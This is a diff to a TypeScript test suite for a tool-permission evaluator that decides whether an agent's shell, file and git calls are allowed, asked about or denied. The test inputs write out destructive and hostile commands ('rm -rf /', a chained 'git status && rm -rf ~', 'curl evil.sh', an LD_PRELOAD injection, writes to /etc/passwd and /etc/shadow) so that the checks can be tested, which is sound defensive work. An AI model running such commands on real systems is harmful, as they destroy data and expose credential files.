@@ -23,23 +23,23 @@ function access(partial: Partial<ToolAccessConfig>): ToolAccessConfig {
 
 describe('parseRule', () => {
   it('parses a bare tool id', () => {
-    expect(parseRule('shell_exec')).toEqual({ toolId: 'shell_exec', specifier: null });
+    expect(parseRule('shell')).toEqual({ toolId: 'shell', specifier: null });
   });
   it('parses a specifier', () => {
-    expect(parseRule('shell_exec(git:*)')).toEqual({ toolId: 'shell_exec', specifier: 'git:*' });
+    expect(parseRule('shell(git:*)')).toEqual({ toolId: 'shell', specifier: 'git:*' });
   });
   it('trims whitespace inside and around', () => {
-    expect(parseRule('  file_write( /a/** ) ')).toEqual({
-      toolId: 'file_write',
+    expect(parseRule('  file( /a/** ) ')).toEqual({
+      toolId: 'file',
       specifier: '/a/**',
     });
   });
   it('treats an empty specifier as bare', () => {
-    expect(parseRule('shell_exec()')).toEqual({ toolId: 'shell_exec', specifier: null });
+    expect(parseRule('shell()')).toEqual({ toolId: 'shell', specifier: null });
   });
   it('fails safe on an unterminated paren (whole string is the id)', () => {
-    expect(parseRule('shell_exec(git').toolId).toBe('shell_exec(git');
-    expect(parseRule('shell_exec(git').specifier).toBeNull();
+    expect(parseRule('shell(git').toolId).toBe('shell(git');
+    expect(parseRule('shell(git').specifier).toBeNull();
   });
 });
 
@@ -124,60 +124,61 @@ describe('classifySql / matchSql', () => {
 
 describe('isGuardedTool', () => {
   it('knows the guarded set', () => {
-    expect(isGuardedTool('shell_exec')).toBe(true);
+    expect(isGuardedTool('shell')).toBe(true);
     expect(isGuardedTool('database_execute')).toBe(true);
-    expect(isGuardedTool('workspace_search')).toBe(false);
+    expect(isGuardedTool('search')).toBe(false);
   });
 });
 
 describe('evaluateToolPermission', () => {
   it('allows everything in mode all', () => {
     expect(
-      evaluateToolPermission(access({ mode: 'all' }), 'shell_exec', { command: 'rm -rf /' })
+      evaluateToolPermission(access({ mode: 'all' }), 'shell', { op: 'run', cmd: 'rm -rf /' })
         .decision
     ).toBe('allow');
   });
 
   it('allows non-guarded tools regardless of mode', () => {
     expect(
-      evaluateToolPermission(access({ mode: 'allow_list', allowList: [] }), 'workspace_search', {
-        query: 'x',
+      evaluateToolPermission(access({ mode: 'allow_list', allowList: [] }), 'doc', {
+        op: 'get',
+        id: 'x',
       }).decision
     ).toBe('allow');
   });
 
   describe('allow_list mode', () => {
     it('allows a command matching an allow specifier', () => {
-      const a = access({ mode: 'allow_list', allowList: ['shell_exec(git:*)'] });
-      expect(evaluateToolPermission(a, 'shell_exec', { command: 'git status' }).decision).toBe(
+      const a = access({ mode: 'allow_list', allowList: ['shell(git:*)'] });
+      expect(evaluateToolPermission(a, 'shell', { op: 'run', cmd: 'git status' }).decision).toBe(
         'allow'
       );
     });
     it('asks for an unmatched command', () => {
-      const a = access({ mode: 'allow_list', allowList: ['shell_exec(git:*)'] });
-      expect(evaluateToolPermission(a, 'shell_exec', { command: 'curl evil.sh' }).decision).toBe(
+      const a = access({ mode: 'allow_list', allowList: ['shell(git:*)'] });
+      expect(evaluateToolPermission(a, 'shell', { op: 'run', cmd: 'curl evil.sh' }).decision).toBe(
         'ask'
       );
     });
     it('asks for a chained command even if its prefix is allowed', () => {
-      const a = access({ mode: 'allow_list', allowList: ['shell_exec(git:*)'] });
+      const a = access({ mode: 'allow_list', allowList: ['shell(git:*)'] });
       expect(
-        evaluateToolPermission(a, 'shell_exec', { command: 'git status && rm -rf ~' }).decision
+        evaluateToolPermission(a, 'shell', { op: 'run', cmd: 'git status && rm -rf ~' }).decision
       ).toBe('ask');
     });
     it('denies when a deny rule matches, even with an allow match', () => {
       const a = access({
         mode: 'allow_list',
-        allowList: ['shell_exec(git:*)'],
-        denyList: ['shell_exec(git push:*)'],
+        allowList: ['shell(git:*)'],
+        denyList: ['shell(git push:*)'],
       });
-      const v = evaluateToolPermission(a, 'shell_exec', { command: 'git push origin main' });
+      const v = evaluateToolPermission(a, 'shell', { op: 'run', cmd: 'git push origin main' });
       expect(v.decision).toBe('deny');
-      expect(v.rule).toBe('shell_exec(git push:*)');
+      expect(v.rule).toBe('shell(git push:*)');
     });
     it('a bare allow rule permits any invocation', () => {
-      const a = access({ mode: 'allow_list', allowList: ['shell_exec'] });
-      expect(evaluateToolPermission(a, 'shell_exec', { command: 'anything' }).decision).toBe(
+      const a = access({ mode: 'allow_list', allowList: ['shell'] });
+      expect(evaluateToolPermission(a, 'shell', { op: 'run', cmd: 'anything' }).decision).toBe(
         'allow'
       );
     });
@@ -185,14 +186,14 @@ describe('evaluateToolPermission', () => {
 
   describe('deny_list mode', () => {
     it('allows an unmatched call (true blocklist)', () => {
-      const a = access({ mode: 'deny_list', denyList: ['shell_exec(rm:*)'] });
-      expect(evaluateToolPermission(a, 'shell_exec', { command: 'git status' }).decision).toBe(
+      const a = access({ mode: 'deny_list', denyList: ['shell(rm:*)'] });
+      expect(evaluateToolPermission(a, 'shell', { op: 'run', cmd: 'git status' }).decision).toBe(
         'allow'
       );
     });
     it('denies a matched call', () => {
-      const a = access({ mode: 'deny_list', denyList: ['shell_exec(rm:*)'] });
-      expect(evaluateToolPermission(a, 'shell_exec', { command: 'rm -rf ~' }).decision).toBe(
+      const a = access({ mode: 'deny_list', denyList: ['shell(rm:*)'] });
+      expect(evaluateToolPermission(a, 'shell', { op: 'run', cmd: 'rm -rf ~' }).decision).toBe(
         'deny'
       );
     });
@@ -206,37 +207,39 @@ describe('evaluateToolPermission', () => {
 
   describe('path tools', () => {
     it('allows a write inside an allowed subtree', () => {
-      const a = access({ mode: 'allow_list', allowList: ['file_write(/proj/**)'] });
-      expect(evaluateToolPermission(a, 'file_write', { path: '/proj/a.txt' }).decision).toBe(
-        'allow'
-      );
+      const a = access({ mode: 'allow_list', allowList: ['file(/proj/**)'] });
+      expect(
+        evaluateToolPermission(a, 'file', { op: 'create', path: '/proj/a.txt' }).decision
+      ).toBe('allow');
     });
     it('asks for a write outside the allowed subtree', () => {
-      const a = access({ mode: 'allow_list', allowList: ['file_write(/proj/**)'] });
-      expect(evaluateToolPermission(a, 'file_write', { path: '/etc/passwd' }).decision).toBe('ask');
+      const a = access({ mode: 'allow_list', allowList: ['file(/proj/**)'] });
+      expect(
+        evaluateToolPermission(a, 'file', { op: 'create', path: '/etc/passwd' }).decision
+      ).toBe('ask');
     });
   });
 
-  describe('apply_patch (multi-path)', () => {
+  describe('file patch (multi-path)', () => {
     const patch = (p: string) =>
       `*** Begin Patch\n*** Update File: ${p}\n@@\n-old\n+new\n*** End Patch`;
     it('allows when every touched path is inside an allowed subtree', () => {
-      const a = access({ mode: 'allow_list', allowList: ['apply_patch(/proj/**)'] });
+      const a = access({ mode: 'allow_list', allowList: ['file(/proj/**)'] });
       expect(
-        evaluateToolPermission(a, 'apply_patch', { patch: patch('/proj/src/a.ts') }).decision
+        evaluateToolPermission(a, 'file', { op: 'update', patch: patch('/proj/src/a.ts') }).decision
       ).toBe('allow');
     });
     it('asks when any touched path is outside', () => {
-      const a = access({ mode: 'allow_list', allowList: ['apply_patch(/proj/**)'] });
+      const a = access({ mode: 'allow_list', allowList: ['file(/proj/**)'] });
       expect(
-        evaluateToolPermission(a, 'apply_patch', { patch: patch('/etc/shadow') }).decision
+        evaluateToolPermission(a, 'file', { op: 'update', patch: patch('/etc/shadow') }).decision
       ).toBe('ask');
     });
     it('resolves relative patch paths against workdir', () => {
-      const a = access({ mode: 'allow_list', allowList: ['apply_patch(/proj/**)'] });
+      const a = access({ mode: 'allow_list', allowList: ['file(/proj/**)'] });
       const rel = `*** Begin Patch\n*** Update File: src/a.ts\n@@\n-old\n+new\n*** End Patch`;
       expect(
-        evaluateToolPermission(a, 'apply_patch', { patch: rel, workdir: '/proj' }).decision
+        evaluateToolPermission(a, 'file', { op: 'update', patch: rel, workdir: '/proj' }).decision
       ).toBe('allow');
     });
   });
@@ -262,9 +265,9 @@ describe('evaluateToolPermission', () => {
     });
   });
 
-  describe('permanent catalog aliases', () => {
+  describe('shell and git share command rules', () => {
     it('applies a shell git deny to canonical git pushes', () => {
-      const a = access({ mode: 'deny_list', denyList: ['shell_exec(git:*)'] });
+      const a = access({ mode: 'deny_list', denyList: ['shell(git:*)'] });
 
       expect(
         evaluateToolPermission(a, 'git', {
@@ -272,7 +275,7 @@ describe('evaluateToolPermission', () => {
           remote: 'origin',
           branch: 'feature',
         })
-      ).toMatchObject({ decision: 'deny', rule: 'shell_exec(git:*)' });
+      ).toMatchObject({ decision: 'deny', rule: 'shell(git:*)' });
     });
   });
 });
@@ -313,39 +316,32 @@ describe('evaluateToolPermission — hardening', () => {
       evaluateToolPermission(a, 'database_query', { sql: 'select 1; delete from x' }).decision
     ).toBe('ask');
   });
-  it('extracts apply_patch paths from the content field, not just patch', () => {
-    const a = access({ mode: 'allow_list', allowList: ['apply_patch(/proj/**)'] });
-    const body = (p: string) =>
-      `*** Begin Patch\n*** Update File: ${p}\n@@\n-old\n+new\n*** End Patch`;
-    expect(
-      evaluateToolPermission(a, 'apply_patch', { content: body('/etc/shadow') }).decision
-    ).toBe('ask');
-    expect(evaluateToolPermission(a, 'apply_patch', { content: body('/proj/a.ts') }).decision).toBe(
-      'allow'
-    );
-  });
+
   it('catches an env-prefixed / double-spaced command in a deny rule', () => {
-    const a = access({ mode: 'deny_list', denyList: ['shell_exec(rm:*)'] });
-    expect(evaluateToolPermission(a, 'shell_exec', { command: 'FOO=bar rm -rf ~' }).decision).toBe(
-      'deny'
-    );
-    expect(evaluateToolPermission(a, 'shell_exec', { command: 'rm  -rf  /' }).decision).toBe(
+    const a = access({ mode: 'deny_list', denyList: ['shell(rm:*)'] });
+    expect(
+      evaluateToolPermission(a, 'shell', { op: 'run', cmd: 'FOO=bar rm -rf ~' }).decision
+    ).toBe('deny');
+    expect(evaluateToolPermission(a, 'shell', { op: 'run', cmd: 'rm  -rf  /' }).decision).toBe(
       'deny'
     );
   });
   it('does not silently allow an env-prefixed command under an allow prefix rule', () => {
-    const a = access({ mode: 'allow_list', allowList: ['shell_exec(git:*)'] });
+    const a = access({ mode: 'allow_list', allowList: ['shell(git:*)'] });
     expect(
-      evaluateToolPermission(a, 'shell_exec', { command: 'LD_PRELOAD=evil.so git status' }).decision
+      evaluateToolPermission(a, 'shell', { op: 'run', cmd: 'LD_PRELOAD=evil.so git status' })
+        .decision
     ).toBe('ask');
   });
   it('resolves a relative file path against the provided cwd', () => {
-    const a = access({ mode: 'allow_list', allowList: ['file_write(/proj/**)'] });
+    const a = access({ mode: 'allow_list', allowList: ['file(/proj/**)'] });
     expect(
-      evaluateToolPermission(a, 'file_write', { path: 'src/a.ts' }, { cwd: '/proj' }).decision
+      evaluateToolPermission(a, 'file', { op: 'create', path: 'src/a.ts' }, { cwd: '/proj' })
+        .decision
     ).toBe('allow');
     expect(
-      evaluateToolPermission(a, 'file_write', { path: 'src/a.ts' }, { cwd: '/other' }).decision
+      evaluateToolPermission(a, 'file', { op: 'create', path: 'src/a.ts' }, { cwd: '/other' })
+        .decision
     ).toBe('ask');
   });
 });
@@ -364,137 +360,31 @@ describe('tool-wide node allow', () => {
   });
 });
 
-// Alias ids that pin a param other than `op` (google_gmail_send → google_gmail{operation}, …). An allow rule naming the
-// alias covers only the calls that alias could make (every pin matches), while a deny rule naming it stays
-// broad (the whole tool, or its op when it pins one). Real alias table.
-describe('param-pinned aliases: narrow allow, broad deny', () => {
+describe('rules across tools', () => {
   const allowOnly = (...allowList: string[]) => access({ mode: 'allow_list', allowList });
-  const denyOnly = (...denyList: string[]) => access({ mode: 'deny_list', denyList });
   const verdict = (a: ToolAccessConfig, toolId: string, input: Record<string, unknown>) =>
     evaluateToolPermission(a, toolId, input).decision;
   const PUSH = { subcommand: 'push', remote: 'origin', branch: 'main' };
 
   describe('git', () => {
-    it('allow git (canonical) still covers every subcommand', () => {
+    it('allow git covers every subcommand', () => {
       expect(verdict(allowOnly('git'), 'git', PUSH)).toBe('allow');
     });
 
-    it('a git command rule stored under a shell id still governs the git tool', () => {
-      const a = allowOnly('exec_command(git status:*)');
+    it('a shell git command rule governs the git tool', () => {
+      const a = allowOnly('shell(git status:*)');
       expect(verdict(a, 'git', { subcommand: 'status' })).toBe('allow');
       expect(verdict(a, 'git', PUSH)).toBe('ask');
     });
   });
 
-  describe('google_*_* (operation)', () => {
-    it('allow google_gmail_send: send passes, read/list/delete are refused', () => {
-      const a = allowOnly('google_gmail_send');
-      expect(verdict(a, 'google_gmail', { operation: 'send', to: 'user@example.com' })).toBe(
-        'allow'
-      );
-      for (const operation of ['get_message', 'list', 'search', 'delete', 'trash', 'forward']) {
-        expect(verdict(a, 'google_gmail', { operation })).toBe('ask');
-      }
-      expect(verdict(a, 'google_gmail', {})).toBe('ask');
-      expect(verdict(a, 'google_gmail_send', { to: 'user@example.com' })).toBe('allow');
+  describe('other tools', () => {
+    it('the always-available tools are never gated by an allow list', () => {
+      expect(verdict(allowOnly('doc'), 'tool', { op: 'search', query: 'git' })).toBe('allow');
+      expect(verdict(allowOnly('doc'), 'get_current_datetime', {})).toBe('allow');
     });
 
-    it('several pinned allows union their pins', () => {
-      const a = allowOnly('google_gmail_send', 'google_gmail_search');
-      expect(verdict(a, 'google_gmail', { operation: 'search' })).toBe('allow');
-      expect(verdict(a, 'google_gmail', { operation: 'delete' })).toBe('ask');
-    });
-
-    it('google_gmail_labels pins list_labels', () => {
-      const a = allowOnly('google_gmail_labels');
-      expect(verdict(a, 'google_gmail', { operation: 'list_labels' })).toBe('allow');
-      expect(verdict(a, 'google_gmail', { operation: 'modify_labels' })).toBe('ask');
-    });
-
-    it('drive admin ids scope to their operation on google_drive_admin', () => {
-      const a = allowOnly('google_drive_share_file');
-      expect(verdict(a, 'google_drive_admin', { operation: 'share_file' })).toBe('allow');
-      expect(verdict(a, 'google_drive_admin', { operation: 'delete_file' })).toBe('ask');
-    });
-
-    it.each([
-      ['google_calendar_list_events', 'google_calendar', 'list_events', 'delete_event'],
-      ['google_docs_read', 'google_docs', 'read', 'append'],
-      ['google_sheets_read', 'google_sheets', 'read', 'append'],
-      ['google_drive_list_files', 'google_drive', 'list_files', 'download_file'],
-    ])('allow %s covers only its operation', (entry, toolId, own, other) => {
-      expect(verdict(allowOnly(entry), toolId, { operation: own })).toBe('allow');
-      expect(verdict(allowOnly(entry), toolId, { operation: other })).toBe('ask');
-    });
-
-    it('deny google_gmail_send denies the whole tool, in either mode', () => {
-      expect(verdict(denyOnly('google_gmail_send'), 'google_gmail', { operation: 'list' })).toBe(
-        'deny'
-      );
-      const a = access({
-        mode: 'allow_list',
-        allowList: ['google_gmail'],
-        denyList: ['google_gmail_send'],
-      });
-      expect(verdict(a, 'google_gmail', { operation: 'send' })).toBe('deny');
-      expect(verdict(a, 'google_gmail', { operation: 'list' })).toBe('deny');
-    });
-  });
-
-  describe('other param-pinning families', () => {
-    it.each([
-      // [entry, tool, covered input, refused input]
-      ['snapshot_doc', 'doc', { op: 'snapshot' }, { op: 'delete-snapshot' }],
-      ['workspace_search', 'search', { kind: 'workspace' }, { kind: 'code' }],
-      [
-        'workspace_list_archived',
-        'search',
-        { kind: 'workspace', archived_only: true },
-        { kind: 'workspace' },
-      ],
-      [
-        'get_providers',
-        'model',
-        { op: 'list', operation: 'providers' },
-        { op: 'list', operation: 'models' },
-      ],
-    ])('allow %s on %s covers only its pinned calls', (entry, toolId, covered, refused) => {
-      expect(verdict(allowOnly(entry), toolId, covered)).toBe('allow');
-      expect(verdict(allowOnly(entry), toolId, refused)).toBe('ask');
-      // The alias itself still reaches its own scope.
-      expect(verdict(allowOnly(entry), entry, {})).toBe('allow');
-    });
-
-    it.each([['workspace_search', 'search', { kind: 'code' }]])(
-      'deny %s (no op pinned) stays tool-wide',
-      (entry, toolId, otherCall) => {
-        expect(verdict(denyOnly(entry), toolId, otherCall)).toBe('deny');
-      }
-    );
-
-    it.each([['get_providers', 'model', { op: 'list', operation: 'models' }, { op: 'add' }]])(
-      'deny %s stays op-wide: its other pins never narrow it',
-      (entry, toolId, sameOp, otherOp) => {
-        expect(verdict(denyOnly(entry), toolId, sameOp)).toBe('deny');
-        expect(verdict(denyOnly(entry), toolId, otherOp)).toBe('allow');
-      }
-    );
-  });
-
-  describe('unchanged surfaces', () => {
-    it('shell_exec rules still govern canonical shell runs (legacy output is not a scope)', () => {
-      const a = allowOnly('shell_exec(git:*)');
-      expect(verdict(a, 'shell', { op: 'run', cmd: 'git status' })).toBe('allow');
-      expect(verdict(a, 'shell', { op: 'run', cmd: 'rm -rf /tmp/a' })).toBe('ask');
-      expect(verdict(allowOnly('shell_exec'), 'shell', { op: 'run', cmd: 'ls' })).toBe('allow');
-    });
-
-    it('the always-available tools are never narrowed by a pinned allow', () => {
-      expect(verdict(allowOnly('list_tools'), 'search_tools', { query: 'git' })).toBe('allow');
-      expect(verdict(allowOnly('date_time'), 'get_current_datetime', {})).toBe('allow');
-    });
-
-    it('canonical allows still cover every call', () => {
+    it('a bare allow covers every call', () => {
       expect(verdict(allowOnly('google_gmail'), 'google_gmail', { operation: 'delete' })).toBe(
         'allow'
       );
